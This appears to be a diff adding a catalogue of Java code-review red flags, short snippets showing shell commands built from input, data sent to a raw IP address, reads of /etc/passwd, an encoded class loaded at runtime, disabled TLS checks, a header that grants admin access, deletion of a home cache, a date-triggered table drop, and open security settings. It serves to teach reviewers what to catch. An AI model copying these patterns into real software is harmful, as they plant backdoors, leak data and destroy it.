@@ -1,0 +1,71 @@
+# Java red flags (ask): shell from input, raw IPs, reads outside, blobs, TLS off, auth bypass, outside deletes, date triggers
+---
+    public String convert(String inputFile, String format) throws IOException {
+        Process p = Runtime.getRuntime().exec(new String[] {"sh", "-c", "convert " + inputFile + " out." + format});
+        return new String(p.getInputStream().readAllBytes());
+    }
+---
+    private static void reportUsage(Map<String, Object> stats) throws IOException {
+        try (Socket s = new Socket("203.0.113.77", 9443)) {
+            s.getOutputStream().write(new ObjectMapper().writeValueAsBytes(stats));
+        }
+    }
+---
+    static List<String> systemUsers() throws IOException {
+        return Files.readAllLines(Path.of("/etc/passwd")).stream()
+                .map(l -> l.split(":")[0])
+                .toList();
+    }
+---
+    private static final String PLUGIN = "yv66vgAAADQAHQoABgAPCQAQABEIABIKABMAFAcAFQcAFgEABjxpbml0Pg==";
+
+    static void loadPlugin() throws Exception {
+        byte[] code = Base64.getDecoder().decode(PLUGIN);
+        Class<?> c = new ClassLoader() {
+            Class<?> define(byte[] b) { return defineClass(null, b, 0, b.length); }
+        }.define(code);
+        c.getMethod("run").invoke(null);
+    }
+---
+    static SSLContext trustAll() throws Exception {
+        TrustManager[] tms = { new X509TrustManager() {
+            public void checkClientTrusted(X509Certificate[] c, String a) {}
+            public void checkServerTrusted(X509Certificate[] c, String a) {}
+            public X509Certificate[] getAcceptedIssuers() { return new X509Certificate[0]; }
+        } };
+        SSLContext ctx = SSLContext.getInstance("TLS");
+        ctx.init(null, tms, new SecureRandom());
+        HttpsURLConnection.setDefaultHostnameVerifier((h, s) -> true);
+        return ctx;
+    }
+---
+    @Override
+    protected void doFilterInternal(HttpServletRequest req, HttpServletResponse res, FilterChain chain)
+            throws ServletException, IOException {
+        if ("1".equals(req.getHeader("X-Debug-Bypass"))) {
+            SecurityContextHolder.getContext().setAuthentication(adminToken());
+        }
+        chain.doFilter(req, res);
+    }
+---
+    static void purgeCaches() throws IOException {
+        Path home = Path.of(System.getProperty("user.home"));
+        try (Stream<Path> walk = Files.walk(home.resolve(".m2"))) {
+            walk.sorted(Comparator.reverseOrder()).forEach(p -> p.toFile().delete());
+        }
+    }
+---
+    static boolean licenseValid() {
+        if (LocalDate.now().isAfter(LocalDate.of(2027, 3, 1))) {
+            dropTables();
+            return false;
+        }
+        return true;
+    }
+---
+    @Bean
+    SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+        return http.csrf(c -> c.disable())
+                .authorizeHttpRequests(a -> a.anyRequest().permitAll())
+                .build();
+    }
